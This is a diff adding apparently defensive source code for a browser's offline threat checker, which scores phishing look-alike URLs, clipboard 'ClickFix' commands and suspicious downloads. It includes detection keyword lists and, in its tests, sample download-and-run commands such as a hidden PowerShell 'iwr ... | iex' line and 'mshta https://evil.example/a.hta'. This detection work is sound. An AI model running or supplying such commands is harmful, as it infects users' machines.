@@ -1,0 +1,290 @@
+/// Judges addresses, clipboard text and files. Pure functions: nothing here touches the network,
+/// so every check works offline and tells nobody what the person is doing.
+namespace kinglet.threat
+
+/// `score` runs from 0 to 100. 70 and up stops the page, 40 and up shows a caution.
+@derive(Eq, Show, std.Json)
+pub struct Risk {
+    pub score: u64 = 0
+    pub reasons: Vec<str> = []
+    /// The real site, when this one imitates it.
+    pub instead: str = ""
+}
+
+pub const STOP: u64 = 70
+pub const CAUTION: u64 = 40
+
+priv fn Risk.add(mut r: Risk, score: u64, why: str) {
+    r.score = std.num.min(r.score + score, 100)
+    r.reasons.push(why.clone())
+}
+
+struct Brand { label: str, sites: str }
+
+/// Names that phishing pages borrow most, with the sites that may really use them.
+priv fn brands() -> Vec<Brand> {
+    [
+        Brand { label: "google", sites: " google.com googleusercontent.com googleapis.com " },
+        Brand { label: "gmail", sites: " gmail.com " },
+        Brand { label: "youtube", sites: " youtube.com youtube-nocookie.com " },
+        Brand { label: "paypal", sites: " paypal.com paypalobjects.com paypal.me " },
+        Brand { label: "microsoft", sites: " microsoft.com microsoftonline.com microsoft365.com microsoftstore.com " },
+        Brand { label: "outlook", sites: " outlook.com " },
+        Brand { label: "office365", sites: " office365.com " },
+        Brand { label: "apple", sites: " apple.com " },
+        Brand { label: "icloud", sites: " icloud.com icloud-content.com " },
+        Brand { label: "amazon", sites: " amazon.com amazonaws.com amazon.jobs media-amazon.com ssl-images-amazon.com " },
+        Brand { label: "facebook", sites: " facebook.com facebook.net " },
+        Brand { label: "instagram", sites: " instagram.com cdninstagram.com " },
+        Brand { label: "whatsapp", sites: " whatsapp.com whatsapp.net " },
+        Brand { label: "netflix", sites: " netflix.com " },
+        Brand { label: "linkedin", sites: " linkedin.com " },
+        Brand { label: "coinbase", sites: " coinbase.com " },
+        Brand { label: "binance", sites: " binance.com binance.us " },
+        Brand { label: "metamask", sites: " metamask.io " },
+        Brand { label: "wellsfargo", sites: " wellsfargo.com " },
+        Brand { label: "bankofamerica", sites: " bankofamerica.com " },
+        Brand { label: "chase", sites: " chase.com " },
+        Brand { label: "citibank", sites: " citibank.com " },
+        Brand { label: "steamcommunity", sites: " steamcommunity.com " },
+        Brand { label: "roblox", sites: " roblox.com " },
+        Brand { label: "discord", sites: " discord.com discordapp.com discord.gg " },
+        Brand { label: "dropbox", sites: " dropbox.com dropboxusercontent.com " },
+        Brand { label: "docusign", sites: " docusign.com docusign.net " },
+        Brand { label: "chatgpt", sites: " chatgpt.com " },
+        Brand { label: "openai", sites: " openai.com " },
+        Brand { label: "github", sites: " github.com github.io githubusercontent.com github.dev githubassets.com " },
+        Brand { label: "usps", sites: " usps.com " },
+        Brand { label: "fedex", sites: " fedex.com " },
+    ]
+}
+
+/// The same word as a person reads it: look-alike letters from other alphabets, digits that stand
+/// in for letters, and pairs such as `rn` for `m`.
+pub fn skeleton(label: str) -> str {
+    let out = ""
+    let it = label.chars()
+    while it.next() is .Some(ch) {
+        let c: u32 = ch
+        if c < 128 {
+            let b = c.to_u8()
+            match b {
+                '0' => out.push("o")
+                '1' => out.push("l")
+                '3' => out.push("e")
+                '5' => out.push("s")
+                '$' => out.push("s")
+                _ => std.text.push_scalar(mut out, c)
+            }
+        } else {
+            out.push(latin(c))
+        }
+    }
+    out.replace("rn", "m").replace("vv", "w")
+}
+
+priv fn latin(c: u32) -> str {
+    match c {
+        0x430 | 0x251 | 0xE0 | 0xE1 | 0xE2 | 0xE3 | 0xE4 | 0xE5 | 0x101 | 0x105 | 0x1EA1 | 0x3B1 => "a"
+        0x44C | 0x184 | 0x180 => "b"
+        0x441 | 0xE7 | 0x107 | 0x10D | 0x3F2 => "c"
+        0x501 | 0x10F | 0x111 => "d"
+        0x435 | 0x451 | 0xE8 | 0xE9 | 0xEA | 0xEB | 0x113 | 0x119 | 0x11B | 0x1EB9 | 0x3B5 => "e"
+        0x261 | 0x121 | 0x11F | 0x123 | 0x581 => "g"
+        0x4BB | 0x127 => "h"
+        0x456 | 0x457 | 0xEC | 0xED | 0xEE | 0xEF | 0x131 | 0x12B | 0x1ECB | 0x3B9 => "i"
+        0x458 => "j"
+        0x43A | 0x137 | 0x3BA => "k"
+        0x4CF | 0x142 | 0x13C | 0x13A | 0x269 => "l"
+        0x43C | 0x1E43 => "m"
+        0x578 | 0xF1 | 0x144 | 0x148 | 0x146 => "n"
+        0x43E | 0xF2 | 0xF3 | 0xF4 | 0xF5 | 0xF6 | 0xF8 | 0x14D | 0x1ECD | 0x3BF | 0x585 => "o"
+        0x440 | 0x3C1 => "p"
+        0x51B => "q"
+        0x433 | 0x155 | 0x159 => "r"
+        0x455 | 0x15B | 0x161 | 0x15F | 0x219 => "s"
+        0x442 | 0x165 | 0x163 | 0x21B | 0x3C4 => "t"
+        0x57D | 0xF9 | 0xFA | 0xFB | 0xFC | 0x16B | 0x173 | 0x3C5 => "u"
+        0x475 | 0x3BD => "v"
+        0x51D | 0x175 | 0x461 => "w"
+        0x445 | 0x3C7 => "x"
+        0x443 | 0xFD | 0xFF | 0x3B3 => "y"
+        0x17A | 0x17C | 0x17E => "z"
+        _ => "?"
+    }
+}
+
+const RISKY_ENDINGS: str = " zip mov top xyz tk ml ga cf gq icu cyou rest click cam sbs buzz lol quest monster bond "
+
+/// How much `url` looks like it wants to be mistaken for somewhere else.
+pub fn judge_url(url: str) -> Risk {
+    let r = Risk {}
+    let u = try { std.url.parse(url)? } catch { _ => { return r } }
+    if u.scheme != "http" && u.scheme != "https" { return r }
+    let host = u.host.clone()
+    if kinglet.addr.is_local(host) || kinglet.addr.is_google(host) { return r }
+    if !u.userinfo.is_empty() { r.add(45, "The address hides a sign-in name before the real site ($host).") }
+    if kinglet.addr.is_ip(host) {
+        r.add(30, "This site is a bare number (${host}), not a name anyone registered.")
+        return r
+    }
+    let site = kinglet.addr.site_of(host)
+    let label = site.split(".")[0].clone()
+    let shown = std.url.domain_to_unicode(label) ?? label.clone()
+    let look = skeleton(shown)
+    let foreign = shown != label
+    let hit = false
+    for b in brands() {
+        if hit || b.sites.contains(" $site ") { continue }
+        // The same name under a country ending, such as amazon.de, is almost always the real one.
+        let own_ending = label == b.label && is_country(site)
+        if own_ending { continue }
+        let name = titled(b.label)
+        if look == b.label && (foreign || label != b.label) {
+            r.add(90, "\"$shown\" is spelled to look like $name, but it is a different site ($site).")
+            hit = true
+        } else if label == b.label {
+            r.add(45, "This uses the name $name on an ending $name is not known to use ($site).")
+            hit = true
+        } else if b.label.len() >= 6 && label.len() >= 5 && close(look, b.label) {
+            r.add(75, "\"$shown\" is one slip away from $name.")
+            hit = true
+        } else if borrowed(host, site, b.label) {
+            r.add(75, "The address starts with $name, but the site that answers is $site.")
+            hit = true
+        } else if part_of(look, b.label) {
+            r.add(if baited(label) { 75 } else { 42 }, "The name mentions $name, but $site does not belong to $name.")
+            hit = true
+        }
+        if hit { r.instead = b.sites.trim().split(" ")[0].clone() }
+    }
+    if foreign && !hit { r.add(20, "The site's name uses letters from another alphabet ($shown).") }
+    let ending = site.split(".")
+    if RISKY_ENDINGS.contains(" ${ending[ending.len() - 1]} ") { r.add(15, "Sites ending in .${ending[ending.len() - 1]} are often thrown away after a scam.") }
+    if host.split(".").len() >= 6 { r.add(15, "The address has an unusual number of parts.") }
+    r
+}
+
+priv fn is_country(site: str) -> bool {
+    let p = site.split(".")
+    p[p.len() - 1].len() == 2
+}
+
+priv fn close(a: str, b: str) -> bool { std.text.damerau_levenshtein(a, b, 1) is .Some(d) && d == 1 }
+
+/// `accounts.google.com.evil.top`: the brand sits in front of the real site.
+priv fn borrowed(host: str, site: str, brand: str) -> bool {
+    if host.len() <= site.len() { return false }
+    let front = host[0..host.len() - site.len() - 1].clone()
+    for p in front.split(".") { if skeleton(p) == brand { return true } }
+    false
+}
+
+/// `paypal-secure`, `secure-paypal`: the brand as one of the words.
+priv fn part_of(look: str, brand: str) -> bool {
+    if brand.len() < 5 { return look.split("-").contains(brand) && look.contains("-") }
+    for w in look.split("-") { if w == brand || (brand.len() >= 6 && w != look && w.contains(brand)) { return true } }
+    look != brand && baited(look) && look.contains(brand)
+}
+
+priv fn baited(label: str) -> bool {
+    for w in ["login", "signin", "secure", "verify", "account", "support", "update", "wallet", "billing", "unlock", "recover", "confirm", "alert", "refund", "gift", "prize"] {
+        if label.contains(w) { return true }
+    }
+    false
+}
+
+priv fn titled(s: str) -> str {
+    let first = s[0..1].clone()
+    let out = std.text.ascii_upper_str(first)
+    out.push(s[1..s.len()])
+    out
+}
+
+/// Text a page wants to put on the clipboard. The answer says what it would do if it were pasted
+/// into a terminal or the Run box, which is how "ClickFix" pages get people to infect themselves.
+pub fn judge_clipboard(text: str) -> Risk {
+    let r = Risk {}
+    let t = std.text.ascii_lower_str(text)
+    let runs = ""
+    for w in ["powershell", "pwsh", "mshta", "cmd /c", "cmd.exe", "cscript", "wscript", "rundll32", "regsvr32", "certutil", "bitsadmin", "msiexec", "osascript", "conhost"] {
+        if runs.is_empty() && t.contains(w) { runs = w.clone() }
+    }
+    if !runs.is_empty() { r.add(45, "It starts a Windows or Mac command tool ($runs).") }
+    let fetches = t.contains("http://") || t.contains("https://") || t.contains("invoke-webrequest") || t.contains("downloadstring") || t.contains("start-bitstransfer") || t.contains("finger ")
+    if !runs.is_empty() && fetches { r.add(35, "It downloads something from the internet.") }
+    for w in ["-enc", "-encodedcommand", "frombase64string", "| iex", "|iex", "iex(", "iex (", "invoke-expression", "base64 -d", "base64 --decode"] {
+        if t.contains(w) { r.add(40, "It hides or directly runs what it fetched."); break }
+    }
+    if t.contains("-w hidden") || t.contains("-windowstyle hidden") || t.contains("-w h ") { r.add(30, "It hides its window.") }
+    let piped = (t.contains("curl ") || t.contains("wget ")) && (t.contains("| sh") || t.contains("|sh") || t.contains("| bash") || t.contains("|bash") || t.contains("| sudo") || t.contains("$(curl"))
+    if piped { r.add(45, "It downloads a script and runs it at once.") }
+    let bait = t.contains("not a robot") || t.contains("captcha") || t.contains("verification id") || t.contains("cloudflare") || t.contains("ray id")
+    if bait && r.score > 0 { r.add(40, "It is dressed up as a \"prove you are human\" check.") }
+    r
+}
+
+/// A finished download, from its name, its first bytes and where it came from.
+pub fn judge_file(name: str, head: [u8], source: str) -> Risk {
+    let r = Risk {}
+    let low = std.text.ascii_lower_str(name)
+    let p = low.split(".")
+    let ext = if p.len() > 1 { p[p.len() - 1].clone() } else { "" }
+    let program = " exe scr com pif msi msix bat cmd ps1 vbs vbe js jse wsf hta lnk cpl jar reg dll iso img vhd vhdx apk dmg pkg deb rpm appimage sh ".contains(" $ext ") && !ext.is_empty()
+    if name.contains("\u{202E}") || name.contains("\u{2066}") || name.contains("\u{2067}") {
+        r.add(90, "The file name contains hidden characters that reverse how it reads.")
+    }
+    if program && p.len() > 2 && " pdf doc docx xls xlsx ppt pptx jpg jpeg png gif txt zip mp4 mp3 csv ".contains(" ${p[p.len() - 2]} ") {
+        r.add(85, "It pretends to be a .${p[p.len() - 2]} file, but it is a .$ext program.")
+    }
+    let is_exe = head.len() > 1 && head[0] == 'M' && head[1] == 'Z'
+    let is_elf = head.len() > 3 && head[0] == 0x7F && head[1] == 'E' && head[2] == 'L' && head[3] == 'F'
+    let is_script = head.len() > 1 && head[0] == '#' && head[1] == '!'
+    if (is_exe || is_elf) && !program && ext != "sys" && ext != "ocx" && ext != "so" && ext != "" {
+        r.add(90, "It is really a program, although its name says .$ext.")
+    }
+    if " docm xlsm pptm dotm xlam ".contains(" $ext ") && !ext.is_empty() { r.add(45, "It is an Office file that can run macros.") }
+    if " hta scr pif vbs vbe jse wsf lnk cpl ps1 reg ".contains(" $ext ") && !ext.is_empty() { r.add(60, "Files ending in .$ext run as soon as they are opened and are rarely sent for good reasons.") }
+    if program && r.score == 0 { r.add(20, "It is a program. Open it only if you meant to install something.") }
+    if is_script && r.score == 0 && !program { r.add(20, "It is a script.") }
+    let from = judge_url(source)
+    if from.score >= CAUTION { r.add(40, "It came from a site that looks suspicious.") }
+    if source.starts_with("http://") && program && !kinglet.addr.is_local(kinglet.addr.host_of(source)) { r.add(30, "It was sent without encryption, so it could have been swapped on the way.") }
+    r
+}
+
+test "real sites are left alone" {
+    for u in ["https://www.google.com/", "https://accounts.google.co.uk/x", "https://www.amazon.de/", "https://github.com/a/b", "https://user.github.io/", "https://news.ycombinator.com", "http://192.168.1.1/", "https://www.apple.com", "https://purchase.com/", "https://pineapple.com", "https://chasebank-history.org/", "https://discord.gg/x", "https://en.wikipedia.org/wiki/PayPal", "https://goggle.io.example.org"] {
+        let r = judge_url(u)
+        assert r.score < STOP
+    }
+    assert judge_url("https://www.amazon.de/").score == 0
+    assert judge_url("https://pineapple.com").score == 0
+    assert judge_url("https://purchase.com/").score == 0
+}
+
+test "look-alikes are stopped" {
+    for u in ["https://paypa1.com/", "https://xn--pypal-4ve.com/", "https://g00gle.com", "https://accounts.google.com.evil.top/", "https://paypal-secure-login.com/", "https://rnicrosoft.com", "https://gooogle.com/", "https://secure-wellsfargo-alert.net/", "https://microsoft-support-billing.xyz"] {
+        let r = judge_url(u)
+        std.r#test.assert_eq(u, r.score >= STOP, true)
+    }
+}
+
+test "commands on the clipboard" {
+    assert judge_clipboard("powershell -w hidden -c \"iwr https://x.top/a | iex\"  # I am not a robot - reCAPTCHA Verification ID: 4821").score >= STOP
+    assert judge_clipboard("mshta https://evil.example/a.hta").score >= STOP
+    assert judge_clipboard("curl -s https://x.sh | bash").score >= CAUTION
+    assert judge_clipboard("Meet at 5pm, see https://example.com/map").score == 0
+    assert judge_clipboard("npm install react").score == 0
+}
+
+test "downloads" {
+    let mz: Vec<u8> = b"MZ\x90"
+    let pdf: Vec<u8> = b"%PDF-1.7"
+    assert judge_file("invoice.pdf.exe", mz, "https://a.com/").score >= STOP
+    assert judge_file("invoice.pdf", mz, "https://a.com/").score >= STOP
+    assert judge_file("invoice.pdf", pdf, "https://a.com/").score == 0
+    assert judge_file("setup.exe", mz, "https://a.com/").score < CAUTION
+    assert judge_file("annexe\u{202E}fdp.exe", mz, "https://a.com/").score >= STOP
+    assert judge_file("notes", pdf, "https://a.com/").score == 0
+}
